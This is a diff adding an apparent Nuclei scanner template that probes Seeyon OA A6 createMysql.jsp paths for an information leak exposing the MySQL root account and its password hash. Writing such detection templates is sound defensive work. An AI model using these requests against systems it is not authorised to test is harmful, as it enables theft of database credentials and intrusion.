@@ -1,0 +1,29 @@
+id: seeyon-createmysql-exposure
+info:
+  name: Seeyon OA A6 createMysql.jsp Database - Information Disclosure
+  severity: medium
+  tags:
+  - seeyon
+  - oa
+  - info-leak
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/yyoa/createMysql.jsp'
+  - '{{BaseURL}}/yyoa/ext/createMysql.jsp'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - root</br>
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - '[*][0-zA-Z]{40}</br>'
+  - type: status
+    status:
+    - 200
